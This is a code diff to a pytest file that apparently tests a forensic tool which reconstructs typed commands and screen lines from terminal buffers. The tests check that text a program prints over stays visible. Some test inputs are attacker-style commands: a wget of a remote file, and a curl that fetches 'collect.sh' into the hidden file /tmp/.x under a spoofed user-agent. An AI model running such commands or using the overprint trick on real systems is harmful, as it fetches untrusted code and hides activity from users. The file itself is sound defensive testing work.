@@ -7,7 +7,14 @@ import pytest
 
 sys.path.insert(0, str(Path(__file__).resolve().parent.parent / "plugins"))
 
-from terminals.text import printable, screen_lines, split_ring, typed_lines  # noqa: E402
+from terminals.text import (  # noqa: E402
+    mark_missing,
+    printable,
+    screen_lines,
+    split_ring,
+    typed_lines,
+    used,
+)
 
 SIZE = 4096
 
@@ -25,8 +32,13 @@ def ring(*writes):
 # split_ring
 
 
+def split(data, head):
+    leftover, recent = split_ring(data, head)
+    return leftover.rstrip(b"\0"), recent
+
+
 def test_unwrapped_buffer_is_all_recent():
-    assert split_ring(*ring(b"id\nls\n")) == (b"", b"id\nls\n")
+    assert split(*ring(b"id\nls\n")) == (b"", b"id\nls\n")
 
 
 def test_wrapped_buffer_is_put_back_in_order():
@@ -42,11 +54,11 @@ def test_buffer_that_is_exactly_full_is_kept_whole():
 def test_text_from_before_a_reset_is_kept_apart():
     data, _ = ring(b"first command\nsecond command\n")
     data = b"new\n" + data[4:]
-    assert split_ring(data, 4) == (b"t command\nsecond command\n", b"new\n")
+    assert split(data, 4) == (b"t command\nsecond command\n", b"new\n")
 
 
 def test_unused_buffer_has_no_text():
-    assert split_ring(bytes(SIZE), 0) == (b"", b"")
+    assert split(bytes(SIZE), 0) == (b"", b"")
 
 
 # typed_lines
@@ -102,8 +114,12 @@ def test_replies_sent_by_the_terminal_program_are_not_typed_text():
     assert typed_lines(b"\x1b[24;80R\x1b[?1;2cid\r") == ["id"]
 
 
-def test_wiped_bytes_separate_what_is_on_either_side():
-    assert typed_lines(b"one\0\0\0\0two\r") == ["one", "two"]
+def test_wiped_bytes_are_marked_and_separate_what_is_on_either_side():
+    assert typed_lines(b"one\0\0\0\0two\r") == ["one", "<zero bytes: 4>", "two"]
+
+
+def test_control_d_that_ended_some_input_is_marked():
+    assert typed_lines(b"cat > note\rhello\r\0ls\r") == ["cat > note", "hello", "<zero bytes: 1>", "ls"]
 
 
 @pytest.mark.parametrize("start", [b"\x1bP", b"\x1b]", b"\x1b^", b"\x1b_", b"\x1bX"])
@@ -175,12 +191,70 @@ def test_erased_characters_do_not_show():
     assert screen_lines(b"$ cat x\x08 \x08y\r\n") == ["$ cat y"]
 
 
-def test_progress_bar_shows_its_last_state():
-    assert screen_lines(b" 10%\r 55%\r100%\r\ndone\r\n") == ["100%", "done"]
+def test_progress_bar_shows_every_state():
+    assert screen_lines(b" 10%\r 55%\r100%\r\ndone\r\n") == [" 10%", " 55%", "100%", "done"]
 
 
-def test_line_redrawn_shorter_loses_its_old_end():
-    assert screen_lines(b"$ long command\r$ id\x1b[K\r\n") == ["$ id"]
+def test_line_redrawn_shorter_keeps_the_old_line_apart():
+    assert screen_lines(b"$ long command\r$ id\x1b[K\r\n") == ["$ long command", "$ id"]
+
+
+@pytest.mark.parametrize(
+    "hide",
+    [
+        b"\rall files are fine",
+        b"\x1b[40Dall files are fine",
+        b"\x1b[1Gall files are fine",
+        b"\r\x1b[Kall files are fine",
+        b"\x1b[2K\rall files are fine",
+        b"\x1b[1K\rall files are fine",
+        b"\r\x1b[90X\rall files are fine",
+        b"\r\x1b[90Pall files are fine",
+    ],
+)
+def test_text_that_a_program_prints_over_is_still_shown(hide):
+    shown = screen_lines(b"wget http://203.0.113.9/x" + hide + b"\r\nid\r\n", 80)
+    assert shown == ["wget http://203.0.113.9/x", "all files are fine", "id"]
+
+
+def test_correcting_a_command_after_an_empty_line_does_not_repeat_it():
+    assert screen_lines(b"\x1b[?2004l\r$ cat xy\x08\x1b[K\x08\x1b[Kz\r\n") == ["$ cat z"]
+
+
+@pytest.mark.parametrize("width", [60, 100, 132])
+def test_wide_command_is_not_garbled_if_the_width_is_unknown(width):
+    command = "$ curl -s -A 'Mozilla/5.0 (X11; Linux x86_64)' -o /tmp/.x http://203.0.113.9/" + "tools/" * 14
+    sent = command[:width] + " \r" + command[width:]
+    assert screen_lines(sent.encode()) == [command[:width], command[width:]]
+
+
+def test_wide_command_is_joined_if_the_width_is_unknown_and_the_shell_took_it_to_be_80():
+    command = "$ curl -s -A 'Mozilla/5.0 (X11; Linux x86_64)' -o /tmp/.x http://203.0.113.9/tools/collect.sh"
+    assert screen_lines((command[:80] + " \r" + command[80:]).encode()) == [command]
+
+
+@pytest.mark.parametrize("width", [0, 1, 80, 65535])
+def test_hostile_cursor_movement_cannot_exhaust_memory(width):
+    for step in (b"\x1b[99999999Cx", b"\x1b[99999999@", b"\x1b[99999999Gx", b"\t", b"x\r"):
+        lines = screen_lines(step * (SIZE // len(step)), width)
+        assert sum(map(len, lines)) < 3_000_000
+
+
+# mark_missing and used
+
+
+def test_bytes_that_are_not_in_the_image_are_marked():
+    absent = b"\0" * 3 + b"\1" * 5 + b"\0" * 3
+    marked = mark_missing(b"id\r" + bytes(5) + b"ls\r", absent)
+    assert typed_lines(marked) == ["id", "<5 bytes missing>", "ls"]
+    assert screen_lines(marked) == ["id", "<5 bytes missing>", "ls"]
+
+
+def test_missing_bytes_count_as_used_only_if_the_text_ran_on_into_them():
+    absent = b"\0" * 4 + b"\1" * 4
+    assert used(b"abcd" + bytes(4), absent) == (b"abcd" + bytes(4), absent)
+    assert used(b"ab" + bytes(6), absent) == (b"ab", b"\0\0")
+    assert used(b"ab" + bytes(6), b"") == (b"ab", b"")
 
 
 def test_edit_in_the_middle_of_a_line():
@@ -224,7 +298,7 @@ def test_command_that_wraps_at_the_edge_of_the_window_stays_whole():
     assert screen_lines(WRAPPED + b"\r\n", width=10) == ["$ xxxxxxxxyyy"]
 
 
-def test_unknown_window_width_is_taken_as_80_columns():
+def test_command_wrapped_at_80_columns_stays_whole_if_the_width_is_unknown():
     text = b"$ " + b"x" * 78 + b" \r" + b"yyy\r\n"
     assert screen_lines(text, width=0) == ["$ " + "x" * 78 + "yyy"]
 
@@ -235,12 +309,13 @@ def test_long_output_is_one_line():
 
 def test_editing_a_wrapped_command_changes_only_its_last_row():
     assert screen_lines(WRAPPED + b"\x08 \x08z\r\n", width=10) == ["$ xxxxxxxxyyz"]
-    assert screen_lines(WRAPPED + b"\r\x1b[Kz\r\n", width=10) == ["$ xxxxxxxxz"]
-    assert screen_lines(WRAPPED + b"\x1b[2K\rz\r\n", width=10) == ["$ xxxxxxxxz"]
+    erased = ["$ xxxxxxxxyyy", "$ xxxxxxxxz"]
+    assert screen_lines(WRAPPED + b"\r\x1b[Kz\r\n", width=10) == erased
+    assert screen_lines(WRAPPED + b"\x1b[2K\rz\r\n", width=10) == erased
 
 
 def test_erasing_to_the_left_keeps_the_right():
-    assert screen_lines(b"abcdef\x1b[4D\x1b[1K\r\n", width=10) == ["   def"]
+    assert screen_lines(b"abcdef\x1b[4D\x1b[1K\r\n", width=10) == ["abcdef", "   def"]
 
 
 @pytest.mark.parametrize("move", [b"C", b"G", b"@", b"D", b"P"])
@@ -279,4 +354,4 @@ def test_command_wrapped_before_the_window_was_widened_stays_whole():
 
 
 def test_line_redrawn_at_the_default_width_is_not_joined():
-    assert screen_lines(b"a" * 81 + b"\r" + b"b" * 81 + b"\r\n", width=100) == ["b" * 81]
+    assert screen_lines(b"a" * 81 + b"\r" + b"b" * 81 + b"\r\n", width=100) == ["a" * 81, "b" * 81]
